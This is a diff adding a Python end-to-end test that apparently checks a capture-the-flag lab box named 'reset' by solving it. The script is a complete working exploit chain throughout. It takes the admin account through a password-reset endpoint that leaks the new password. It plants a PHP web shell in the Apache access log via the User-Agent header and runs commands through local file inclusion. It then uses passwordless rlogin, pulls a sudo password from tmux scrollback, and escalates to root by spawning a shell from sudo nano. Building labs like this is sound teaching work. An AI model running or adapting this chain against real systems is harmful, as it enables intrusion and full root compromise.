@@ -1,0 +1,125 @@
+#!/usr/bin/env python3
+import http.cookiejar
+import json
+import os
+import re
+import subprocess
+import time
+import urllib.parse
+import urllib.request
+from pathlib import Path
+
+import pexpect
+
+BASE = os.environ.get("RESET_BASE_URL", "http://reset")
+ROOT = Path(__file__).resolve().parent
+FLAGS = json.loads((ROOT / "flags.json").read_text(encoding="utf-8"))["flags"]
+cookies = http.cookiejar.CookieJar()
+client = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cookies))
+
+
+def request(path="/", data=None, headers=None):
+    body = urllib.parse.urlencode(data).encode() if data is not None else None
+    req = urllib.request.Request(BASE + path, data=body, headers=headers or {})
+    with client.open(req, timeout=12) as response:
+        return response.read().decode("utf-8", "replace")
+
+
+def require(condition, message):
+    if not condition:
+        raise AssertionError(message)
+
+
+login_page = request("/")
+require("Admin Login" in login_page, "Admin Login page did not load")
+reset = json.loads(request("/reset_password.php", {"username": "admin"}))
+password = reset.get("new_password", "")
+require(re.fullmatch(r"[0-9a-f]{8}", password) is not None,
+        "reset endpoint did not disclose an eight-character hexadecimal password")
+require(bool(reset.get("timestamp")), "reset endpoint omitted its timestamp")
+
+dashboard = request("/index.php", {"username": "admin", "password": password})
+if "Admin Dashboard" not in dashboard:
+    dashboard = request("/dashboard.php")
+require("Admin Dashboard" in dashboard, "recovered password did not authenticate")
+require(FLAGS["web"] in dashboard, "dashboard did not expose the teaching Web Flag")
+
+php_payload = "<?php echo shell_exec($_REQUEST['cmd']); ?>"
+request("/", headers={"User-Agent": "Reset-E2E " + php_payload})
+whoami = request("/dashboard.php", {
+    "file": "/var/log/apache2/access.log",
+    "cmd": "whoami"
+})
+require("www-data" in whoami, "access-log include did not execute as www-data")
+
+user_result = request("/dashboard.php", {
+    "file": "/var/log/apache2/access.log",
+    "cmd": "cat /home/sadm/user.txt"
+})
+require(FLAGS["user"] in user_result, "www-data could not read the exact User Flag")
+
+root_probe = request("/dashboard.php", {
+    "file": "/var/log/apache2/access.log",
+    "cmd": "cat /root/root_279e22f8.txt 2>&1"
+})
+require("Permission denied" in root_probe and FLAGS["root"] not in root_probe,
+        "www-data crossed the Root Flag permission boundary")
+
+local_user = subprocess.run(
+    ["id", "sadm"], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
+)
+require(local_user.returncode == 0, "attacker image is missing its local sadm account")
+
+env = os.environ.copy()
+env.update({"TERM": "xterm", "HOME": "/home/sadm", "USER": "sadm", "LOGNAME": "sadm"})
+child = pexpect.spawn(
+    "su -s /bin/bash -c 'rlogin -l sadm reset' sadm",
+    encoding="utf-8",
+    timeout=30,
+    env=env
+)
+try:
+    prompt = r"sadm@reset:[^\r\n]*[$#] "
+    result = child.expect([prompt, r"Password:", r"Permission denied", pexpect.EOF, pexpect.TIMEOUT])
+    require(result == 0, "trusted rlogin did not provide a passwordless sadm shell")
+
+    child.sendline("tmux capture-pane -p -S -1000 -t sadm_session")
+    child.expect(prompt)
+    pane = child.before
+    match = re.search(
+        r"echo\s+['\"]?([A-Za-z0-9]+)['\"]?\s+\|\s+sudo\s+-S\s+nano\s+/etc/firewall\.sh",
+        pane
+    )
+    require(match is not None, "tmux scrollback did not expose the sudo nano password")
+    sadm_password = match.group(1)
+
+    child.sendline("sudo -S /usr/bin/nano /etc/firewall.sh")
+    result = child.expect([
+        r"\[sudo\] password for sadm:",
+        r"GNU nano",
+        r"File to insert",
+        pexpect.EOF,
+        pexpect.TIMEOUT
+    ], timeout=12)
+    require(result not in (3, 4), "sudo nano did not open")
+    if result == 0:
+        child.sendline(sadm_password)
+        time.sleep(1.0)
+
+    child.sendcontrol("r")
+    time.sleep(0.5)
+    child.sendcontrol("x")
+    child.expect(r"Command to execute:", timeout=12)
+    child.sendline("reset; sh 1>&0 2>&0")
+    time.sleep(1.0)
+    child.sendline("id -u")
+    child.expect(r"(^|\r?\n)0(\r?\n|$)", timeout=12)
+    child.sendline("cat /root/root_279e22f8.txt")
+    child.expect(re.escape(FLAGS["root"]), timeout=12)
+finally:
+    try:
+        child.close(force=True)
+    except Exception:
+        pass
+
+print("PASS: password reset -> admin dashboard/Web Flag -> access-log LFI/RCE -> www-data/User Flag -> trusted rlogin -> tmux password -> sudo nano -> Root Flag.")
